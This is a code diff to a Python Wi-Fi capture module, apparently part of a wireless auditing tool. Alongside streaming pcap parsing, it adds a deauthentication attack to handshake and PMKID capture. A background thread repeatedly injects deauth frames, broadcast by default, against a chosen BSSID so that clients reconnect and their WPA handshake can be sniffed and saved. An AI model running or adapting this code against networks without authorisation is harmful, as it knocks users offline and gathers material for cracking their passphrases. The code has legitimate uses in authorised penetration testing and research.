@@ -1,13 +1,16 @@
 from __future__ import annotations
 
 import struct
+import threading
 import time
+from collections.abc import Callable, Iterator
 from pathlib import Path
+from typing import BinaryIO
 
 from .models import InjectionResult
 from .paths import resolve_outdir
 from .radio import Capability
-from .scan import _sniff_frames, is_eapol_frame
+from .scan import MAX_EAPOL_FRAMES, _sniff_frames, is_eapol_frame
 
 PCAP_MAGIC = 0xA1B2C3D4
 LINKTYPE_IEEE802_11 = 105
@@ -49,8 +52,31 @@ def pcap_has_eapol(data: bytes) -> bool:
     return any(is_eapol_frame(frame) for frame in _pcap_frames(data))
 
 
+def _stream_frames(handle: BinaryIO) -> Iterator[bytes]:
+    """Yield pcap frames from a file handle one record at a time."""
+    header = handle.read(PCAP_HEADER_SIZE)
+    if len(header) < PCAP_HEADER_SIZE or struct.unpack_from("<I", header, 0)[0] != PCAP_MAGIC:
+        return
+    while True:
+        record = handle.read(16)
+        if len(record) < 16:
+            return
+        _, _, included, _ = struct.unpack_from("<IIII", record, 0)
+        if included <= 0:
+            return
+        frame = handle.read(included)
+        if len(frame) < included:
+            return
+        yield frame
+
+
+def pcap_has_eapol_stream(handle) -> bool:
+    return any(is_eapol_frame(frame) for frame in _stream_frames(handle))
+
+
 def verify_capture(path: Path | str) -> bool:
-    return pcap_has_eapol(Path(path).read_bytes())
+    with Path(path).open("rb") as handle:
+        return pcap_has_eapol_stream(handle)
 
 
 def prune_empty_captures(directory: Path | str | None = None) -> int:
@@ -63,35 +89,105 @@ def prune_empty_captures(directory: Path | str | None = None) -> int:
         if not path.name.startswith(CAPTURE_PREFIXES):
             continue
         try:
-            if not pcap_has_eapol(path.read_bytes()):
-                path.unlink()
-                removed += 1
+            with path.open("rb") as handle:
+                if not pcap_has_eapol_stream(handle):
+                    path.unlink()
+                    removed += 1
         except OSError:
             continue
     return removed
 
 
-def _capture_eapol(cap: Capability, duration: float, prefix: str) -> Path | None:
+def _capture_eapol(
+    cap: Capability,
+    duration: float,
+    prefix: str,
+    bssid: str | None = None,
+    client: str | None = None,
+    count: int = 3,
+    sniff: Callable[[str, Callable[[bytes], None], float], None] | None = None,
+    send: Callable[[str, bytes], None] | None = None,
+    outdir: Path | None = None,
+) -> Path | None:
     frames: list[bytes] = []
+    full = threading.Event()
+    sniff = _sniff_frames if sniff is None else sniff
+    send = _send_frame if send is None else send
 
     def on_frame(raw: bytes) -> None:
-        if is_eapol_frame(raw):
+        if len(frames) < MAX_EAPOL_FRAMES and is_eapol_frame(raw):
             frames.append(raw)
+            if len(frames) >= MAX_EAPOL_FRAMES:
+                full.set()
 
-    _sniff_frames(cap.iface, on_frame, duration)
+    stop = threading.Event()
+    trigger: threading.Thread | None = None
+    if bssid is not None:
+        if not cap.can_inject:
+            raise InjectionUnsupportedError(f"{cap.iface} cannot inject frames")
+        frame = build_deauth(bssid, client or "ff:ff:ff:ff:ff:ff")
+        announced = threading.Event()
+
+        def force() -> None:
+            for _ in range(count):
+                try:
+                    send(cap.iface, frame)
+                except OSError:
+                    pass
+            announced.set()
+            while not stop.wait(1.0):
+                try:
+                    send(cap.iface, frame)
+                except OSError:
+                    pass
+
+        trigger = threading.Thread(target=force, daemon=True)
+        trigger.start()
+        announced.wait(timeout=2.0)
+
+    try:
+        sniff(cap.iface, on_frame, duration, stop=full.is_set)
+    finally:
+        stop.set()
+        if trigger is not None:
+            trigger.join(timeout=2.0)
+
     if not frames:
         return None
-    path = resolve_outdir() / f"{prefix}-{cap.iface}-{int(time.time())}.pcap"
+    root = outdir if outdir is not None else resolve_outdir()
+    path = root / f"{prefix}-{cap.iface}-{int(time.time())}.pcap"
     _pcap_write(path, frames)
     return path
 
 
-def capture_handshake(cap: Capability, duration: float) -> Path | None:
-    return _capture_eapol(cap, duration, "handshake")
+def capture_handshake(
+    cap: Capability,
+    duration: float,
+    bssid: str | None = None,
+    client: str | None = None,
+    count: int = 3,
+    sniff: Callable[[str, Callable[[bytes], None], float], None] | None = None,
+    send: Callable[[str, bytes], None] | None = None,
+    outdir: Path | None = None,
+) -> Path | None:
+    return _capture_eapol(
+        cap, duration, "handshake", bssid, client, count, sniff, send, outdir
+    )
 
 
-def capture_pmkid(cap: Capability, duration: float) -> Path | None:
-    return _capture_eapol(cap, duration, "pmkid")
+def capture_pmkid(
+    cap: Capability,
+    duration: float,
+    bssid: str | None = None,
+    client: str | None = None,
+    count: int = 3,
+    sniff: Callable[[str, Callable[[bytes], None], float], None] | None = None,
+    send: Callable[[str, bytes], None] | None = None,
+    outdir: Path | None = None,
+) -> Path | None:
+    return _capture_eapol(
+        cap, duration, "pmkid", bssid, client, count, sniff, send, outdir
+    )
 
 
 def build_deauth(bssid: str, client: str) -> bytes:
